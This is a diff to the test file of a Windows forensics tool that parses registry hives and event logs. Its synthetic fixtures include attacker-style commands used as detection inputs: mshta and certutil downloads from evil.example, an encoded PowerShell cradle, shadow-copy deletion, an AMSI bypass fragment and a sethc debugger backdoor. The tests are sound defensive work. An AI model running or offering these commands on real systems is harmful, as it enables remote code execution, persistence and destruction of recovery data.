@@ -23,6 +23,9 @@ SCRIPT = os.path.join(ROOT, "dork.py")
 sys.path.insert(0, ROOT)
 
 import dork  # noqa: E402
+# A made-up AWS key for the secret-finder tests. It is built at run time so that secret scanners
+# (GitHub push protection) do not mistake the test file for a leaked credential.
+FAKE_AWS_KEY = "AKIA" + "QWERTYUIOPASDFGH"
 
 
 def page_js(*names):
@@ -1754,6 +1757,265 @@ class TestRegf(unittest.TestCase):
         self.assertEqual(st, 400)
         self.assertIn("error", _json.loads(body))
 
+    @staticmethod
+    def build_hive(tree, hive_name="TEST"):
+        """A regf hive from (name, [(value name, type, bytes)], [subtrees], last-write datetime); values over 16344 bytes
+        are stored the way Windows stores them, as 'db' big-data records."""
+        import struct, datetime
+        cells = bytearray()
+
+        def add(payload):
+            total = (4 + len(payload) + 7) & ~7
+            off = len(cells) + 32
+            cell = bytearray(total)
+            struct.pack_into("<i", cell, 0, -total)
+            cell[4:4 + len(payload)] = payload
+            cells.extend(cell)
+            return off
+
+        def value(name, vtype, data):
+            nb = name.encode("latin-1")
+            if len(data) <= 4:
+                size, doff = len(data) | 0x80000000, int.from_bytes(data.ljust(4, b"\0"), "little")
+            elif len(data) > 16344:
+                segs = [add(data[i:i + 16344]) for i in range(0, len(data), 16344)]
+                lst = add(struct.pack("<%dI" % len(segs), *segs))
+                size, doff = len(data), add(b"db" + struct.pack("<HI", len(segs), lst))
+            else:
+                size, doff = len(data), add(data)
+            p = bytearray(20 + len(nb))
+            p[0:2] = b"vk"
+            struct.pack_into("<HIIIH", p, 2, len(nb), size, doff, vtype, 1 if nb else 0)
+            p[20:] = nb
+            return add(bytes(p))
+
+        def key(node):
+            name, vals, kids, when = (list(node) + [None] * 4)[:4]
+            koffs = [key(k) for k in kids or []]
+            sk = add(b"lf" + struct.pack("<H", len(koffs)) + b"".join(struct.pack("<II", o, 0) for o in koffs)) if koffs else 0xFFFFFFFF
+            voffs = [value(*v) for v in vals or []]
+            vl = add(struct.pack("<%dI" % len(voffs), *voffs)) if voffs else 0xFFFFFFFF
+            nb = name.encode("latin-1")
+            p = bytearray(76 + len(nb))
+            p[0:2] = b"nk"
+            struct.pack_into("<H", p, 2, 0x20)
+            w = when or datetime.datetime(2026, 2, 3, tzinfo=datetime.timezone.utc)
+            struct.pack_into("<Q", p, 4, int((w.timestamp() + 11644473600) * 1e7))
+            struct.pack_into("<IIII", p, 20, len(koffs), 0, sk, 0xFFFFFFFF)
+            struct.pack_into("<II", p, 36, len(voffs), vl)
+            struct.pack_into("<H", p, 68, len(nb))
+            p[76:] = nb
+            return add(bytes(p))
+
+        root = key(tree)
+        size = (32 + len(cells) + 4095) & ~4095
+        hbin = bytearray(32)
+        hbin[0:4] = b"hbin"
+        struct.pack_into("<II", hbin, 4, 0, size)
+        body = (bytes(hbin) + bytes(cells)).ljust(size, b"\0")
+        base = bytearray(4096)
+        base[0:4] = b"regf"
+        struct.pack_into("<II", base, 20, 1, 5)
+        struct.pack_into("<II", base, 36, root, len(body))
+        base[48:48 + 2 * len(hive_name)] = hive_name.encode("utf-16-le")
+        return bytes(base) + body
+
+    def test_decoded_artifacts(self):
+        import struct, datetime, codecs
+        U = datetime.timezone.utc
+        sz = lambda t: t.encode("utf-16-le") + b"\0\0"
+        dw = lambda n: struct.pack("<I", n & 0xFFFFFFFF)
+        ft = lambda *a: struct.pack("<Q", int((datetime.datetime(*a, tzinfo=U).timestamp() + 11644473600) * 1e7))
+        st = lambda y, mo, d, h, mi: struct.pack("<8H", y, mo, 0, d, h, mi, 0, 0)
+        S, B, D = 1, 3, 4
+        when = datetime.datetime(2026, 3, 5, 6, 7, 8, tzinfo=U)
+        # ShimCache, Windows 10 layout, big enough (> 16344 bytes) to be stored as big data
+        ents = [("C:\\Users\\alice\\Downloads\\evil.exe", ft(2026, 1, 2, 3, 4, 5))] + \
+               [(f"C:\\Program Files\\Vendor\\tool{i:03d}\\app.exe", ft(2025, 5, 6, 7, 8, 9)) for i in range(299)]
+        shim = bytearray(dw(0x34) + b"\0" * 0x30)
+        for path, t in ents:
+            pb = path.encode("utf-16-le")
+            body = struct.pack("<H", len(pb)) + pb + t + dw(4) + b"DATA"
+            shim += b"10ts" + dw(0) + dw(len(body)) + body
+        self.assertGreater(len(shim), 16344)
+        ua = lambda runs, ms, *t: dw(0) + dw(runs) + dw(runs) + dw(ms) + b"\0" * 44 + ft(*t) + dw(0)
+        F = lambda last, pwset, acb, failed, logons: (b"\0" * 8 + (ft(*last) if last else b"\0" * 8) + b"\0" * 8 + ft(*pwset) + b"\0" * 8
+                                                     + b"\0" * 8 + dw(0) + dw(0) + struct.pack("<HHHH", acb, 0, 0, 0) + struct.pack("<HH", failed, logons) + b"\0" * 12)
+        props = lambda first, last: ("Properties", [], [("{83da6326-97a6-4088-9453-a1923f573b29}", [], [
+            ("0064", [("", 0xFFFF0010, ft(*first))]), ("0066", [("", 0xFFFF0010, ft(*last))])])])
+        tree = ("ROOT", [], [
+            ("Select", [("Current", D, dw(1))]),
+            ("ControlSet001", [], [
+                ("Control", [], [
+                    ("ComputerName", [], [("ComputerName", [("ComputerName", S, sz("DESKTOP-TEST"))])]),
+                    ("TimeZoneInformation", [("TimeZoneKeyName", S, sz("Central Europe Standard Time")), ("ActiveTimeBias", D, dw(-60))]),
+                    ("Windows", [("ShutdownTime", B, ft(2026, 3, 1, 22, 15, 0))]),
+                    ("Session Manager", [], [("AppCompatCache", [("AppCompatCache", B, bytes(shim))])])]),
+                ("Enum", [], [("USBSTOR", [], [
+                    ("Disk&Ven_SanDisk&Prod_Cruzer_Blade&Rev_1.00", [], [
+                        ("4C530001230712103412&0", [("FriendlyName", S, sz("SanDisk Cruzer Blade USB Device"))], [props((2026, 1, 2, 9, 0, 0), (2026, 2, 3, 10, 0, 0))])]),
+                    ("Disk&Ven_Generic&Prod_Flash_Disk&Rev_8.07", [], [("7&2a7b3c1&0", [], [], when)])])]),
+                ("Services", [], [
+                    ("EvilSvc", [("Start", D, dw(2)), ("ImagePath", 2, sz("C:\\ProgramData\\svc\\evil.exe"))]),
+                    ("WinDefend", [("Start", D, dw(2)), ("ImagePath", 2, sz("\"C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\4.18.1\\MsMpEng.exe\""))]),
+                    ("Dnscache", [("Start", D, dw(2)), ("ImagePath", 2, sz("%SystemRoot%\\system32\\svchost.exe -k NetworkService"))]),
+                    ("Tcpip", [], [("Parameters", [], [("Interfaces", [], [
+                        ("{11111111-2222-3333-4444-555555555555}", [("DhcpIPAddress", S, sz("192.168.1.23")), ("DhcpServer", S, sz("192.168.1.1")),
+                                                                    ("DhcpDomain", S, sz("home.lan")), ("LeaseObtainedTime", D, dw(1767225600))]),
+                        ("{66666666-2222-3333-4444-555555555555}", [("DhcpIPAddress", S, sz("0.0.0.0"))])])])])])]),
+            ("Microsoft", [], [
+                ("Windows NT", [], [("CurrentVersion", [
+                    ("ProductName", S, sz("Windows 10 Pro")), ("CurrentBuild", S, sz("22631")), ("DisplayVersion", S, sz("23H2")),
+                    ("UBR", D, dw(3007)), ("EditionID", S, sz("Professional")), ("InstallDate", D, dw(1735689600)),
+                    ("RegisteredOwner", S, sz("Alice"))], [
+                    ("Winlogon", [("Shell", S, sz("explorer.exe")), ("Userinit", S, sz("C:\\Windows\\system32\\userinit.exe,")),
+                                  ("AutoAdminLogon", S, sz("1")), ("DefaultUserName", S, sz("alice")), ("DefaultPassword", S, sz("Summer2026!"))]),
+                    ("Image File Execution Options", [], [("sethc.exe", [("Debugger", S, sz("C:\\Windows\\System32\\cmd.exe"))]),
+                                                          ("notepad.exe", [("GlobalFlag", D, dw(0))])]),
+                    ("NetworkList", [], [("Profiles", [], [
+                        ("{AAAAAAAA-0000-0000-0000-000000000001}", [("ProfileName", S, sz("CoffeeShop WiFi")), ("NameType", D, dw(71)),
+                                                                    ("DateCreated", B, st(2025, 11, 2, 8, 30)), ("DateLastConnected", B, st(2026, 2, 20, 17, 45))]),
+                        ("{AAAAAAAA-0000-0000-0000-000000000002}", [("ProfileName", S, sz("Corp VPN")), ("NameType", D, dw(23)),
+                                                                    ("DateCreated", B, st(2025, 1, 5, 9, 0)), ("DateLastConnected", B, st(2025, 12, 1, 9, 0))])])]),
+                    ("ProfileList", [], [("S-1-5-18", [("ProfileImagePath", 2, sz("%systemroot%\\system32\\config\\systemprofile"))]),
+                                         ("S-1-5-21-1-2-3-1001", [("ProfileImagePath", 2, sz("C:\\Users\\alice"))])])])]),
+                ("Windows", [], [("CurrentVersion", [], [
+                    ("Run", [("OneDrive", S, sz("\"C:\\Users\\alice\\AppData\\Local\\Microsoft\\OneDrive\\OneDrive.exe\" /background")),
+                             ("Updater", S, sz("powershell.exe -w hidden -enc SQBFAFgA")),
+                             ("Helper", S, sz("C:\\Users\\alice\\AppData\\Roaming\\helper\\helper.exe"))]),
+                    ("Uninstall", [], [("7-Zip", [("DisplayName", S, sz("7-Zip 23.01 (x64)")), ("DisplayVersion", S, sz("23.01")),
+                                                  ("Publisher", S, sz("Igor Pavlov")), ("InstallDate", S, sz("20250110"))]),
+                                       ("{no-name}", [("SystemComponent", D, dw(1))])])])])]),
+            ("SAM", [], [("Domains", [], [("Account", [], [("Users", [], [
+                ("000001F4", [("F", B, F(None, (2025, 1, 1, 0, 0, 0), 0x0211, 0, 0))]),
+                ("000001F5", [("F", B, F(None, (2025, 1, 1, 0, 0, 0), 0x0214, 0, 0))]),
+                ("000003E9", [("F", B, F((2026, 3, 4, 8, 9, 10), (2026, 1, 15, 12, 0, 0), 0x0210, 3, 42))]),
+                ("Names", [], [("Administrator", [("", 0x1F4, b"")]), ("Guest", [("", 0x1F5, b"")]), ("alice", [("", 0x3E9, b"")])])])])])]),
+            ("Software", [], [
+                ("Microsoft", [], [
+                    ("Windows", [], [("CurrentVersion", [], [
+                        ("Run", [("Evil", S, sz("mshta.exe http://evil.example/x.hta"))]),
+                        ("Explorer", [], [
+                            ("UserAssist", [], [("{CEBFF5CD-ACE2-4F4F-9178-9926F41749EA}", [], [("Count", [
+                                (codecs.encode("{6D809377-6AF0-444B-8957-A3773F02200E}\\Mozilla Firefox\\firefox.exe", "rot_13"), B, ua(14, 125000, 2026, 3, 1, 12, 0, 0)),
+                                (codecs.encode("C:\\Users\\alice\\Downloads\\evil.exe", "rot_13"), B, ua(1, 0, 2026, 3, 2, 13, 0, 0)),
+                                (codecs.encode("UEME_CTLSESSION", "rot_13"), B, b"\0" * 1612)])])]),
+                            ("RecentDocs", [("0", B, sz("report.docx") + b"\x14\x00shellitem"), ("1", B, sz("secret.pdf") + b"\x10\x00junk"),
+                                            ("MRUListEx", B, dw(1) + dw(0) + dw(0xFFFFFFFF))], [], when),
+                            ("RunMRU", [("a", S, sz("cmd\\1")), ("b", S, sz("\\\\fileserver\\share\\1")), ("MRUList", S, sz("ba"))]),
+                            ("WordWheelQuery", [("0", B, sz("passwords")), ("MRUListEx", B, dw(0) + dw(0xFFFFFFFF))]),
+                            ("TypedPaths", [("url1", S, sz("C:\\Users\\alice\\Desktop\\loot")), ("url2", S, sz("\\\\fileserver\\share"))]),
+                            ("MountPoints2", [], [("##fileserver#share", [], [], when), ("{abcdef01-0000-0000-0000-000000000000}", [], [],
+                                                                                         datetime.datetime(2026, 1, 1, tzinfo=U))])])])]),
+                    ("Internet Explorer", [], [("TypedURLs", [("url1", S, sz("http://intranet.local/"))]),
+                                               ("TypedURLsTime", [("url1", B, ft(2026, 2, 2, 2, 2, 2))])])])]),
+            ("Root", [], [("InventoryApplicationFile", [], [("evil.exe|0123456789abcdef", [
+                ("LowerCaseLongPath", S, sz("c:\\users\\alice\\downloads\\evil.exe")), ("FileId", S, sz("0000" + "ab" * 20)),
+                ("Publisher", S, sz("")), ("LinkDate", S, sz("01/02/2026 03:04:05"))])])])])
+        d = dork.analyze_regf(self.build_hive(tree, "SYNTH"))
+        self.assertNotIn("error", d)
+        self.assertEqual(d["warnings"], [])
+        a = {x["id"]: x for x in d["artifacts"]}
+        kv = lambda sid: dict(a[sid]["rows"])
+        sysd = kv("system")
+        self.assertEqual(sysd["Computer name"], "DESKTOP-TEST")
+        self.assertIn("UTC+01:00", sysd["Time zone"])
+        self.assertEqual(sysd["Last shutdown"], "2026-03-01 22:15:00 UTC")
+        usb = a["usb"]["rows"]
+        self.assertEqual(usb[0], ["SanDisk Cruzer Blade USB Device", "4C530001230712103412", "2026-01-02 09:00:00 UTC", "2026-02-03 10:00:00 UTC", ""])
+        self.assertEqual((usb[1][0], usb[1][1][:11], usb[1][3]), ("Generic Flash Disk", "7&2a7b3c1&0", "2026-03-05 06:07:08 UTC"))
+        self.assertEqual(a["ifaces"]["rows"], [["192.168.1.23", "192.168.1.1", "home.lan", "2026-01-01 00:00:00 UTC", "{11111111-2222-3333-4444-555555555555}"]])
+        shim = a["shimcache"]
+        self.assertEqual((shim["total"], shim["rows"][0]), (300, ["C:\\Users\\alice\\Downloads\\evil.exe", "2026-01-02 03:04:05 UTC"]))
+        osd = kv("os")
+        self.assertTrue(osd["Windows"].startswith("Windows 11 Pro"))                        # build 22631 says "Windows 10" in the hive
+        self.assertEqual((osd["Version"], osd["Installed"]), ("23H2 build 22631.3007", "2025-01-01 00:00:00 UTC"))
+        nets = a["networks"]["rows"]
+        self.assertEqual(nets[0], ["CoffeeShop WiFi", "wireless", "2025-11-02 08:30:00", "2026-02-20 17:45:00"])  # last connected first
+        self.assertEqual(nets[1][:2], ["Corp VPN", "VPN"])
+        self.assertIn(["C:\\Users\\alice", "S-1-5-21-1-2-3-1001", "2026-02-03 00:00:00 UTC"], a["profiles"]["rows"])
+        auto = {(r[0], r[1]): r for r in a["autostart"]["rows"]}
+        self.assertEqual(auto[("Run (all users)", "OneDrive")][3], "")                       # a known per-user app: not flagged
+        self.assertEqual(auto[("Run (all users)", "Updater")][3], "script host or download cradle")
+        self.assertEqual(auto[("Run (all users)", "Helper")][3], "runs from a user-writable folder")
+        self.assertEqual(auto[("Run (this user)", "Evil")][3], "script host or download cradle")
+        self.assertIn(("IFEO sethc.exe", "Debugger"), auto)
+        self.assertIn(("Service EvilSvc", "automatic"), auto)
+        self.assertFalse(any("WinDefend" in k[0] or "Dnscache" in k[0] for k in auto))      # Defender's ProgramData folder is known
+        self.assertIn("3 automatic services in total", a["autostart"]["note"])
+        self.assertEqual(a["programs"]["rows"], [["7-Zip 23.01 (x64)", "23.01", "Igor Pavlov", "2025-01-10", "2026-02-03 00:00:00 UTC"]])
+        sam = {r[0]: r for r in a["sam"]["rows"]}
+        self.assertEqual(sam["alice"], ["alice", "1001", "2026-03-04 08:09:10 UTC", "2026-01-15 12:00:00 UTC", "42", "3", "", "enabled"])
+        self.assertEqual((sam["Administrator"][7], sam["Guest"][7], sam["Administrator"][2]), ("disabled", "enabled", "never"))
+        ua = a["userassist"]["rows"]
+        self.assertEqual(ua[0], ["C:\\Users\\alice\\Downloads\\evil.exe", "program", 1, "", "2026-03-02 13:00:00 UTC"])   # newest first
+        self.assertEqual(ua[1], ["%ProgramFiles%\\Mozilla Firefox\\firefox.exe", "program", 14, "2m 5s", "2026-03-01 12:00:00 UTC"])
+        self.assertEqual(len(ua), 2)                                                          # UEME_ entries are bookkeeping
+        self.assertEqual(a["recentdocs"]["rows"], [[1, "secret.pdf"], [2, "report.docx"]])
+        self.assertIn("2026-03-05 06:07:08 UTC", a["recentdocs"]["note"])
+        self.assertEqual(a["runmru"]["rows"], [[1, "\\\\fileserver\\share"], [2, "cmd"]])
+        self.assertEqual(a["wordwheel"]["rows"], [[1, "passwords"]])
+        self.assertEqual(a["typed"]["rows"], [["Explorer address bar", "C:\\Users\\alice\\Desktop\\loot", ""], ["Explorer address bar", "\\\\fileserver\\share", ""],
+                                              ["Internet Explorer / Edge (legacy)", "http://intranet.local/", "2026-02-02 02:02:02 UTC"]])
+        self.assertEqual(a["mounts"]["rows"][0], ["\\\\fileserver\\share", "network share", "2026-03-05 06:07:08 UTC"])
+        self.assertEqual(a["amcache"]["rows"], [["c:\\users\\alice\\downloads\\evil.exe", "ab" * 20, "", "01/02/2026 03:04:05", "2026-02-03 00:00:00 UTC"]])
+        titles = [(f["level"], f["title"]) for f in d["findings"]]
+        for want in [("high", "Automatic logon is on and the password is stored in the registry"),
+                     ("high", "Debugger set for sethc.exe (Image File Execution Options)"),
+                     ("high", "Autostart entry Updater (Run (all users)) script host or download cradle"),
+                     ("high", "Autostart entry Evil (Run (this user)) script host or download cradle"),
+                     ("medium", "Autostart entry Helper (Run (all users)) runs from a user-writable folder"),
+                     ("medium", "Service that starts by itself runs from a user-writable folder: EvilSvc"),
+                     ("medium", "The Guest account is enabled"), ("medium", "Account Guest needs no password")]:
+            self.assertIn(want, titles)
+        self.assertIn("DefaultPassword: Summer2026!", next(f["evidence"] for f in d["findings"] if f["title"].startswith("Automatic logon")))
+        self.assertEqual([f["level"] for f in d["findings"]], sorted((f["level"] for f in d["findings"]), key=["high", "medium", "low"].index))
+        self.assertFalse(any("OneDrive" in f["evidence"] or "Winlogon Shell" in f["title"] for f in d["findings"]))
+        json.dumps(d)
+        # the command line prints the decoded tables and exits 2 on a high finding
+        with tempfile.TemporaryDirectory() as tmp:
+            hp = os.path.join(tmp, "SYNTH.hive")
+            with open(hp, "wb") as fh: fh.write(self.build_hive(tree, "SYNTH"))
+            r = subprocess.run([sys.executable, SCRIPT, "--regf", hp], env=ENV, stdout=subprocess.PIPE, stdin=subprocess.DEVNULL, timeout=60)
+        out = r.stdout.decode("utf-8", "replace")
+        self.assertEqual(r.returncode, 2)
+        for part in ("Programs this user started (UserAssist) (2)", "%ProgramFiles%\\Mozilla Firefox\\firefox.exe", "USB storage devices (USBSTOR)",
+                     "Debugger set for sethc.exe", "Computer name:", "DESKTOP-TEST", "Programs Windows checked (ShimCache) (300)", "… and 260 more"):
+            self.assertIn(part, out)
+
+    def test_artifacts_robust(self):
+        """Hostile or odd data in the known keys: short values, wrong types, a broken big-data record, an old ShimCache layout."""
+        import struct
+        S, B, D = 1, 3, 4
+        tree = ("ROOT", [], [
+            ("Select", [("Current", B, b"\x01")]),                                  # too short for a DWORD
+            ("ControlSet001", [], [("Control", [], [("Session Manager", [], [("AppCompatCache", [("AppCompatCache", B, struct.pack("<I", 0xBADC0FEE) + b"\0" * 200)])])])]),
+            ("SAM", [], [("Domains", [], [("Account", [], [("Users", [], [("000003E9", [("F", B, b"\x01\x02")]),
+                                                                            ("Names", [], [("bob", [("", 0x3E9, b"")]), ("ghost", [])])])])])]),
+            ("Software", [], [("Microsoft", [], [("Windows", [], [("CurrentVersion", [], [("Explorer", [], [
+                ("UserAssist", [], [("{CEBFF5CD-ACE2-4F4F-9178-9926F41749EA}", [], [("Count", [("abc", B, b"\x01"), ("def", S, "x".encode("utf-16-le"))])])]),
+                ("RecentDocs", [("0", B, b"\x41"), ("MRUListEx", B, b"\x00\x00\x00\x00\x05\x00\x00\x00\xff\xff\xff\xff")]),
+                ("RunMRU", [("MRUList", S, b"")])])])])])])])
+        d = dork.analyze_regf(self.build_hive(tree))
+        a = {x["id"]: x for x in d["artifacts"]}
+        self.assertEqual(a["shimcache"]["rows"], [])
+        self.assertIn("pre-Windows 10 layout", a["shimcache"]["note"])
+        self.assertEqual(a["sam"]["rows"], [["bob", "1001", "", "", "", "", "", ""]])
+        self.assertNotIn("userassist", a)
+        self.assertEqual(a["recentdocs"]["rows"], [[1, "\ufffd"]])                   # one stray byte; the missing "5" is skipped
+        dirty = bytearray(self.build_hive(("ROOT", [], [])))
+        dirty[4:8] = struct.pack("<I", 7)                                             # primary 7, secondary 0
+        d = dork.analyze_regf(bytes(dirty))
+        self.assertTrue(d["dirty"])
+        self.assertIn("transaction logs (.LOG1/.LOG2)", d["warnings"][0])
+        self.assertFalse(dork.analyze_regf(self.build_hive(("ROOT", [], [])))["dirty"])
+        hive = bytearray(self.build_hive(("ROOT", [("Big", B, b"x" * 20000)], [])))
+        i = hive.index(b"db")
+        hive[i + 4:i + 8] = struct.pack("<I", 0x7FFFFFF0)                               # the segment list points nowhere
+        d = dork.analyze_regf(bytes(hive))
+        self.assertNotIn("error", d)
+        json.dumps(d)
+
 
 class TestYara(unittest.TestCase):
     DATA = b"MZ\x90\x00 this file mentions PowerShell and \xde\xad\x00\x00\xbe\xef and http://10.0.0.1/c2"
@@ -2010,6 +2272,96 @@ class TestEvtx(unittest.TestCase):
     def test_route_post_empty(self):
         st, ct, resp, _ = dork.web_route_post("/api/evtx", b"")
         self.assertEqual(st, 400)
+
+    def test_detections(self):
+        """The rules on synthetic records, rendered the way the parser renders them; benign events stay quiet."""
+        import datetime, html as _html
+        t0 = datetime.datetime(2026, 3, 1, 10, 0, 0)
+        recs = []
+
+        def ev(eid, provider, data, sec=0, user_data=""):
+            xml = ('<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><Provider Name="%s"/>'
+                   '<EventID>%s</EventID><Computer>PC1</Computer></System>' % (provider, eid))
+            xml += user_data or ("<EventData>" + "".join('<Data Name="%s">%s</Data>' % (k, _html.escape(v, quote=True)) for k, v in data.items()) + "</EventData>")
+            recs.append({"id": len(recs) + 1, "time": (t0 + datetime.timedelta(seconds=sec)).strftime("%Y-%m-%dT%H:%M:%SZ"), "xml": xml + "</Event>"})
+
+        SEC, SYSMON = "Microsoft-Windows-Security-Auditing", "Microsoft-Windows-Sysmon"
+        for i in range(12):                                                       # guessing one account
+            ev("4625", SEC, {"TargetUserName": "bob", "TargetDomainName": "CORP", "Status": "0xc000006d", "SubStatus": "0xc000006a",
+                             "LogonType": "10", "IpAddress": "5.6.7.8"}, sec=i * 10)
+        for i in range(6):                                                        # spraying many accounts
+            ev("4625", SEC, {"TargetUserName": f"user{i}", "SubStatus": "0xC0000064", "LogonType": "3", "IpAddress": "198.51.100.9"}, sec=200 + i * 30)
+        ev("4624", SEC, {"TargetUserName": "bob", "TargetDomainName": "CORP", "LogonType": "10", "IpAddress": "5.6.7.8"}, sec=400)
+        ev("4624", SEC, {"TargetUserName": "eve", "LogonType": "9", "LogonProcessName": "seclogo  ", "ProcessName": "C:\\x\\m.exe"}, sec=410)
+        for u in ("SYSTEM", "DWM-1", "PC1$", "ANONYMOUS LOGON"):
+            ev("4624", SEC, {"TargetUserName": u, "LogonType": "5"}, sec=420)
+        ev("4624", SEC, {"TargetUserName": "alice", "LogonType": "2", "IpAddress": "-", "WorkstationName": "PC1"}, sec=430)
+        ev("4732", SEC, {"TargetUserName": "Administrators", "TargetSid": "S-1-5-32-544", "MemberSid": "S-1-5-21-1-2-3-1005",
+                         "SubjectUserName": "eve"}, sec=500)
+        ev("4720", SEC, {"TargetUserName": "backdoor", "SubjectUserName": "eve"}, sec=505)
+        ev("7045", "Service Control Manager", {"ServiceName": "PSEXESVC", "ImagePath": "%SystemRoot%\\PSEXESVC.exe"}, sec=510)
+        ev("7045", "Service Control Manager", {"ServiceName": "Foo", "ImagePath": "\"C:\\Program Files\\Foo\\foo.exe\""}, sec=511)
+        ev("4698", SEC, {"TaskName": "\\Updater", "TaskContent": "<Task><Actions><Exec><Command>powershell.exe</Command>"
+                         "<Arguments>-enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA</Arguments></Exec></Actions></Task>"}, sec=520)
+        ev("4698", SEC, {"TaskName": "\\Backup", "TaskContent": "<Task><Exec><Command>C:\\Program Files\\Backup\\b.exe</Command></Exec></Task>"}, sec=521)
+        ev("4688", SEC, {"NewProcessName": "C:\\Windows\\System32\\vssadmin.exe", "CommandLine": "vssadmin.exe Delete Shadows /all /quiet"}, sec=530)
+        ev("4688", SEC, {"NewProcessName": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "cmd.exe /c whoami /all",
+                         "ParentProcessName": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE"}, sec=531)
+        ev("4688", SEC, {"NewProcessName": "C:\\Windows\\notepad.exe", "CommandLine": "notepad.exe C:\\notes\\enc.txt",
+                         "ParentProcessName": "C:\\Windows\\explorer.exe"}, sec=532)
+        ev("4688", SEC, {"NewProcessName": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+                         "CommandLine": "powershell.exe -ExecutionPolicy Bypass -File C:\\scripts\\inventory.ps1"}, sec=533)
+        ev("1", SYSMON, {"Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil.exe -urlcache -split -f http://evil.example/x.exe x.exe",
+                         "ParentImage": "C:\\Windows\\System32\\cmd.exe"}, sec=540)
+        ev("10", SYSMON, {"SourceImage": "C:\\Temp\\x.exe", "TargetImage": "C:\\Windows\\system32\\lsass.exe", "GrantedAccess": "0x1010"}, sec=550)
+        ev("10", SYSMON, {"SourceImage": "C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\4.18\\MsMpEng.exe",
+                          "TargetImage": "C:\\Windows\\system32\\lsass.exe", "GrantedAccess": "0x1010"}, sec=551)
+        ev("4104", "Microsoft-Windows-PowerShell", {"ScriptBlockText": "$a=[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils')"}, sec=560)
+        ev("5001", "Microsoft-Windows-Windows Defender", {"Product Name": "Microsoft Defender Antivirus"}, sec=570)
+        for i in range(6):
+            ev("4769", SEC, {"TargetUserName": "bob@CORP.LOCAL", "ServiceName": f"svc{i}", "TicketEncryptionType": "0x17", "Status": "0x0"}, sec=600 + i * 20)
+        ev("4769", SEC, {"TargetUserName": "carol@CORP.LOCAL", "ServiceName": "PC1$", "TicketEncryptionType": "0x17", "Status": "0x0"}, sec=700)
+        ev("4768", SEC, {"TargetUserName": "svc_legacy", "PreAuthType": "0", "Status": "0x0", "IpAddress": "::ffff:10.0.0.7"}, sec=710)
+        ev("1102", "Microsoft-Windows-Eventlog", {}, sec=800, user_data="<UserData><LogFileCleared><SubjectUserName>eve</SubjectUserName></LogFileCleared></UserData>")
+        d = dork.evtx_detect(recs)
+        rules = {x["rule"]: x for x in d["detections"]}
+        self.assertEqual(set(rules), {"brute-force", "spray", "fail-then-ok", "rdp-public", "pth", "admin-group", "user-created", "service-sus",
+                                      "task-sus", "recovery-off", "office-shell", "discovery", "certutil", "lsass-access", "ps-amsi",
+                                      "defender-off", "kerberoast", "asrep", "log-cleared"})
+        self.assertEqual([x["level"] for x in d["detections"]][:1], ["high"])
+        self.assertIn("bob: 12 failures in total, from 5.6.7.8", rules["brute-force"]["examples"][0]["detail"])
+        self.assertIn("198.51.100.9: 6 accounts", rules["spray"]["examples"][0]["detail"])
+        self.assertIn("12 failures in the 30 minutes before, then a remote desktop logon from 5.6.7.8", rules["fail-then-ok"]["examples"][0]["detail"])
+        self.assertEqual((rules["lsass-access"]["count"], rules["service-sus"]["count"], rules["task-sus"]["count"]), (1, 1, 1))  # Defender, Foo, Backup: quiet
+        self.assertIn("PSEXESVC", rules["service-sus"]["examples"][0]["detail"])
+        self.assertEqual(rules["log-cleared"]["examples"][0]["detail"], "by eve (Security log)")
+        self.assertEqual((rules["kerberoast"]["technique"], rules["pth"]["technique"]), ("T1558.003", "T1550.002"))
+        self.assertTrue(all(x["advice"] for x in d["detections"]))
+        self.assertFalse(any("notepad" in e["detail"] or "inventory.ps1" in e["detail"] for x in d["detections"] for e in x["examples"]))
+        users = {(g["user"], g["logon_type"]): g for g in d["logons"]}
+        self.assertEqual(set(users), {("CORP\\bob", "remote desktop"), ("eve", "new credentials (runas /netonly)"), ("alice", "interactive")})
+        self.assertEqual(users[("alice", "interactive")]["source"], "PC1")
+        fails = {g["user"]: g for g in d["failed_logons"]}
+        self.assertEqual((fails["CORP\\bob"]["count"], fails["CORP\\bob"]["reason"], fails["CORP\\bob"]["source"]), (12, "wrong password", "5.6.7.8"))
+        self.assertEqual(fails["user3"]["reason"], "no such user")
+        self.assertEqual(d["failed_logons"][0]["user"], "CORP\\bob")                        # most attempts first
+        self.assertEqual(dork.evtx_detect([]), {"detections": [], "logons": [], "failed_logons": []})
+        json.dumps(d)
+        self.assertEqual(self.res["detections"], [])                                       # the fixture's 1102 is not from the Eventlog provider
+        self.assertIn("logons", self.res)
+
+    def test_detection_windows_are_linear(self):
+        """50,000 failures from one source: the sliding windows must not be quadratic."""
+        import time as _t
+        recs = [{"id": i, "time": "2026-03-01T10:%02d:%02dZ" % (i // 60 % 60, i % 60),
+                 "xml": '<Event><System><Provider Name="Microsoft-Windows-Security-Auditing"/><EventID>4625</EventID></System><EventData>'
+                        '<Data Name="TargetUserName">u%d</Data><Data Name="IpAddress">203.0.113.7</Data></EventData></Event>' % (i % 4)}
+                for i in range(50000)]
+        s0 = _t.time()
+        d = dork.evtx_detect(recs)
+        self.assertLess(_t.time() - s0, 20)
+        self.assertNotIn("spray", {x["rule"] for x in d["detections"]})                  # 4 accounts only
+        self.assertIn("brute-force", {x["rule"] for x in d["detections"]})
 
 
 class TestHuntQueries(unittest.TestCase):
@@ -2714,7 +3066,7 @@ class _SiteHandler(http.server.BaseHTTPRequestHandler):
                      "/swagger.json": b'{"swagger": "2.0", "paths": {"/users": {}}}',
                      "/graphql?query=%7B__schema%7BqueryType%7Bname%7D%7D%7D": b'{"data": {"__schema": {"queryType": {"name": "Query"}}}}',
                      "/admin/": b'<html><form method="post"><input name="u"><input type="password" name="p"></form></html>',
-                     "/static/app.js": b'var cfg = {aws: "AKIAQWERTYUIOPASDFGH"};\n//# sourceMappingURL=app.js.map\n',
+                     "/static/app.js": b'var cfg = {aws: "' + FAKE_AWS_KEY.encode() + b'"};\n//# sourceMappingURL=app.js.map\n',
                      "/static/app.js.map": b'{"version": 3, "sources": ["src/app.ts"], "mappings": "AAAA", '
